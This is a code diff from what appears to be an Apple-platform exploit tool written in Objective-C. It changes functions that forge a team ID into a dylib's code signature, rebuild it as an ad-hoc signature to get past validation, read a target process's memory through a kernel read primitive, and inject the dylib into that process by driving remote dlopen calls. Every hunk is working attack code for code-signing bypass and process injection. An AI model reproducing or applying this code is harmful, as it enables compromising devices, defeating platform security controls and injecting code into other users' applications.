@@ -10294,30 +10294,6 @@ static BOOL RCDuoReadTargetMemoryViaAperture(
 }
 
 
-static BOOL RCDuoReadTargetMemoryAcrossPages(
-    uint64_t targetProc, uint64_t va, void *out, size_t size,
-    krw_log_block_t logger, NSError **error) {
-    if (!size || size > 4096) return NO;
-    uint8_t *dst = out;
-    size_t done = 0;
-    while (done < size) {
-        uint64_t cur = va + done;
-        size_t pageRemain = (size_t)(0x4000 - (cur & 0x3fff));
-        size_t chunk = size - done;
-        if (chunk > pageRemain) chunk = pageRemain;
-        if (chunk > 0x100) chunk = 0x100;
-        NSError *chunkError = nil;
-        if (!RCDuoReadTargetMemoryViaAperture(targetProc, cur,
-                dst + done, chunk, logger, &chunkError)) {
-            if (error) *error = chunkError ?: RCError(282,
-                @"target memory page read failed");
-            return NO;
-        }
-        done += chunk;
-    }
-    return YES;
-}
-
 static uint64_t RCDuoSbxCanonical(uint64_t raw) {
     uint64_t pointer = RCPointerForAccess(raw);
     if (!RCIsKernelPointer(pointer)) {
@@ -11331,8 +11307,59 @@ static BOOL RCDuoPatchDylibTeamID(const uint8_t *payload, size_t payloadSize,
     }
     uint32_t addLen = (uint32_t)teamLen + 1;
     uint64_t oldCdEnd = (uint64_t)cdOff + cdLen;
-    uint32_t newSigLen = makeAdhoc ? (36u + cdLen + addLen + 20u) :
-                                     (sigLen + addLen);
+    uint32_t oldFlags = RCDuoBE32(cd + 12);
+    uint32_t newSigLen = 0;
+    uint32_t keepCount = 0, keepType[32], keepOff[32], keepLen[32];
+    if (makeAdhoc) {
+        /* Rebuild an ad-hoc superblob: keep every embedded blob except the
+         * CMS signature wrapper (CSSLOT_SIGNATURESLOT=0x10000), append the
+         * forged team ID to the CodeDirectory and mark CS_ADHOC.  Keeping the
+         * requirements/entitlements blobs preserves the CodeDirectory special
+         * slot hashes. */
+        for (uint32_t i = 0; i < count; ++i) {
+            uint32_t type = RCDuoBE32(sig + 12 + i * 8);
+            uint32_t off = RCDuoBE32(sig + 12 + i * 8 + 4);
+            if (type == 0x10000u) continue;
+            if (type == 0) {
+                if (keepCount >= 32) {
+                    if (error) *error = RCError(280,
+                        @"team-id patch: too many embedded blobs");
+                    return NO;
+                }
+                keepType[keepCount] = type;
+                keepOff[keepCount] = off;
+                keepLen[keepCount] = cdLen + addLen;
+                keepCount++;
+                continue;
+            }
+            if (off + 8 > sigLen) {
+                if (error) *error = RCError(280,
+                    @"team-id patch: blob offset out of range");
+                return NO;
+            }
+            uint32_t blen = RCDuoBE32(sig + off + 4);
+            if (blen < 8 || (uint64_t)off + blen > sigLen ||
+                keepCount >= 32) {
+                if (error) *error = RCError(280,
+                    @"team-id patch: invalid embedded blob length");
+                return NO;
+            }
+            keepType[keepCount] = type;
+            keepOff[keepCount] = off;
+            keepLen[keepCount] = blen;
+            keepCount++;
+        }
+        uint64_t totalLen = 12u + (uint64_t)keepCount * 8u;
+        for (uint32_t i = 0; i < keepCount; ++i) totalLen += keepLen[i];
+        if (totalLen > UINT32_MAX) {
+            if (error) *error = RCError(280,
+                @"team-id patch: ad-hoc signature too large");
+            return NO;
+        }
+        newSigLen = (uint32_t)totalLen;
+    } else {
+        newSigLen = sigLen + addLen;
+    }
     if ((uint64_t)sigOff + newSigLen > payloadSize ||
         newSigLen > sigSize) {
         if (error) *error = RCError(280,
@@ -11348,36 +11375,27 @@ static BOOL RCDuoPatchDylibTeamID(const uint8_t *payload, size_t payloadSize,
         return NO;
     }
     memcpy(out, payload, payloadSize);
-    uint32_t oldFlags = RCDuoBE32(cd + 12);
     if (makeAdhoc) {
-        /* Rebuild a minimal ad-hoc superblob: only the CodeDirectory (with the
-         * forged team ID and CS_ADHOC flag), an empty requirements blob and an
-         * empty signature wrapper.  This drops the CMS signature that would
-         * otherwise fail validation after modifying the CodeDirectory. */
-        uint64_t newCdLen = (uint64_t)cdLen + addLen;
-        uint64_t reqOff = 36u + newCdLen;
-        uint64_t wrapOff = reqOff + 12u;
         memset(tmp, 0, newSigLen);
         RCDuoPutBE32(tmp + 0, 0xfade0cc0u);
         RCDuoPutBE32(tmp + 4, newSigLen);
-        RCDuoPutBE32(tmp + 8, 3);
-        RCDuoPutBE32(tmp + 12, 0);
-        RCDuoPutBE32(tmp + 16, 36);
-        RCDuoPutBE32(tmp + 20, 2);
-        RCDuoPutBE32(tmp + 24, (uint32_t)reqOff);
-        RCDuoPutBE32(tmp + 28, 0x10000u);
-        RCDuoPutBE32(tmp + 32, (uint32_t)wrapOff);
-        memcpy(tmp + 36, cd, cdLen);
-        uint8_t *ncd = tmp + 36;
-        RCDuoPutBE32(ncd + 4, (uint32_t)newCdLen);
-        RCDuoPutBE32(ncd + 12, oldFlags | 0x2u);
-        RCDuoPutBE32(ncd + 48, cdLen);
-        memcpy(tmp + 36 + cdLen, teamID, addLen);
-        RCDuoPutBE32(tmp + reqOff, 0xfade0c01u);
-        RCDuoPutBE32(tmp + reqOff + 4, 12);
-        RCDuoPutBE32(tmp + reqOff + 8, 0);
-        RCDuoPutBE32(tmp + wrapOff, 0xfade0b01u);
-        RCDuoPutBE32(tmp + wrapOff + 4, 8);
+        RCDuoPutBE32(tmp + 8, keepCount);
+        uint64_t cursor = 12u + (uint64_t)keepCount * 8u;
+        for (uint32_t i = 0; i < keepCount; ++i) {
+            RCDuoPutBE32(tmp + 12 + i * 8, keepType[i]);
+            RCDuoPutBE32(tmp + 16 + i * 8, (uint32_t)cursor);
+            if (keepType[i] == 0) {
+                memcpy(tmp + cursor, cd, cdLen);
+                uint8_t *ncd = tmp + cursor;
+                RCDuoPutBE32(ncd + 4, cdLen + addLen);
+                RCDuoPutBE32(ncd + 12, oldFlags | 0x2u);
+                RCDuoPutBE32(ncd + 48, cdLen);
+                memcpy(tmp + cursor + cdLen, teamID, addLen);
+            } else {
+                memcpy(tmp + cursor, sig + keepOff[i], keepLen[i]);
+            }
+            cursor += keepLen[i];
+        }
         memset(out + sigOff, 0, sigSize);
         memcpy(out + sigOff, tmp, newSigLen);
     } else {
@@ -11510,13 +11528,16 @@ static void RCDuoLogRemoteDlerror(
     errorLength &= 0xffffffffULL;
     RCLog(logger, @"RC DUO INJECT dlerror_len=%llu %@",
           (unsigned long long)errorLength, label);
-    if (errorLength == 0 || errorLength > 2047) return;
-    char errBuf[2048];
+    if (errorLength == 0) return;
+    char errBuf[260];
     memset(errBuf, 0, sizeof(errBuf));
-    if (RCDuoReadTargetMemoryAcrossPages(targetProc, errorString,
-            errBuf, (size_t)errorLength + 1, logger, NULL)) {
+    size_t toRead = (size_t)errorLength + 1;
+    if (toRead > sizeof(errBuf) - 1) toRead = sizeof(errBuf) - 1;
+    if (RCDuoReadTargetMemoryViaAperture(targetProc, errorString,
+            errBuf, toRead, logger, NULL)) {
         errBuf[sizeof(errBuf) - 1] = 0;
-        RCLog(logger, @"RC DUO INJECT dlerror=%@ [%s]", errBuf, label.UTF8String);
+        RCLog(logger, @"RC DUO INJECT dlerror=%s [%@]",
+              errBuf, label);
     } else {
         RCLog(logger, @"RC DUO INJECT dlerror_read_failed %@", label);
     }
@@ -11630,7 +11651,7 @@ static BOOL RCDuoInjectDylibBodyLocal(
         RCLog(logger, @"RC DUO INJECT target team=%@ category=%u flags=0x%08x",
               [NSString stringWithUTF8String:teamID] ?: @"<bad>",
               catVal, statusVal);
-        if (!RCDuoPatchDylibTeamID(payload, payloadSize, teamID, NO,
+        if (!RCDuoPatchDylibTeamID(payload, payloadSize, teamID, YES,
                 &patchedPayload, &stagePayloadSize, logger, &operationError)) {
             goto cleanup;
         }
@@ -11677,7 +11698,7 @@ static BOOL RCDuoInjectDylibBodyLocal(
     snprintf(pathBuf, sizeof(pathBuf), "%s%s%s", envBuf,
              envBuf[envLength2 - 1] == '/' ? "" : "/", stageName);
     RCLog(logger,
-          @"RC DUO INJECT local_stage path=%s target_pid=%d bytes=%zu mode=keep-cms tmpdir=%@",
+          @"RC DUO INJECT local_stage path=%s target_pid=%d bytes=%zu mode=adhoc tmpdir=%@",
           pathBuf, targetPID, stagePayloadSize,
           [NSString stringWithUTF8String:envBuf] ?: @"<non-utf8>");
     struct stat dirSt;
@@ -11725,66 +11746,11 @@ static BOOL RCDuoInjectDylibBodyLocal(
     if (!handle || !canonicalHandle) {
         RCDuoLogRemoteDlerror(signer, targetThread, targetOriginalOptions,
             exceptionPort, pending, pendingActive, dlerrorFn, strlenFn,
-            targetProc, logger, @"keep-cms");
-        /* Retry with a clean ad-hoc signature rebuilt from the original
-         * dylib: this drops the CMS signature that the CodeDirectory edit
-         * invalidated while keeping every code-page hash unchanged. */
-        uint8_t *adhocPayload = NULL;
-        size_t adhocSize = 0;
-        NSError *adhocError = nil;
-        if (RCDuoPatchDylibTeamID(payload, payloadSize, teamID, YES,
-                &adhocPayload, &adhocSize, logger, &adhocError)) {
-            char stageName2[64] = {0};
-            snprintf(stageName2, sizeof(stageName2),
-                     "mirsa_ad_%d_%llu.dylib", (int)targetPID,
-                     (unsigned long long)(mach_absolute_time() & 0xffffffULL));
-            char pathBuf2[512] = {0};
-            snprintf(pathBuf2, sizeof(pathBuf2), "%s%s%s", envBuf,
-                     envBuf[envLength2 - 1] == '/' ? "" : "/", stageName2);
-            RCLog(logger,
-                  @"RC DUO INJECT local_stage path=%s target_pid=%d bytes=%zu mode=adhoc",
-                  pathBuf2, targetPID, adhocSize);
-            if (RCDuoStageLocalFile(pathBuf2, adhocPayload, adhocSize,
-                    logger, &adhocError) &&
-                RCDuoRemoteSpill(signer, targetThread, targetOriginalOptions,
-                    exceptionPort, pending, pendingActive, pathBuffer,
-                    (const uint8_t *)(uintptr_t)pathBuf2,
-                    strlen(pathBuf2) + 1, setjmpFn, logger, &adhocError) &&
-                RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
-                    exceptionPort, pending, pendingActive, dlopenFn,
-                    pathBuffer, 2, 0, 0, &handle, logger, &adhocError,
-                    @"local-dlopen-adhoc")) {
-                canonicalHandle = handle & kDuoUserVAMask;
-                if (handle && canonicalHandle) {
-                    strlcpy(pathBuf, pathBuf2, sizeof(pathBuf));
-                    RCLog(logger,
-                          @"RC DUO INJECT adhoc_retry=PASS handle=0x%016llx path=%s",
-                          handle, pathBuf2);
-                    operationError = nil;
-                    goto dlopen_ok;
-                }
-                RCDuoLogRemoteDlerror(signer, targetThread,
-                    targetOriginalOptions, exceptionPort, pending,
-                    pendingActive, dlerrorFn, strlenFn, targetProc, logger,
-                    @"adhoc");
-                if (!adhocError) adhocError = RCError(268,
-                    @"target ad-hoc dlopen returned null");
-            } else if (!adhocError) {
-                adhocError = RCError(268,
-                    @"ad-hoc dylib retry staging/dispatch failed");
-            }
-            RCLog(logger, @"RC DUO INJECT adhoc_retry=FAIL error=%@",
-                  adhocError.localizedDescription ?: @"unknown");
-        } else {
-            RCLog(logger, @"RC DUO INJECT adhoc_patch=FAIL error=%@",
-                  adhocError.localizedDescription ?: @"unknown");
-        }
-        if (adhocPayload) free(adhocPayload);
+            targetProc, logger, @"adhoc");
         operationError = RCError(268, [NSString stringWithFormat:
             @"target dlopen returned null handle=0x%016llx", handle]);
         goto cleanup;
     }
-dlopen_ok:
     RCLog(logger,
           @"RC DUO INJECT dlopen=PASS handle=0x%016llx target_pid=%d path=%s",
           handle, targetPID, pathBuf);
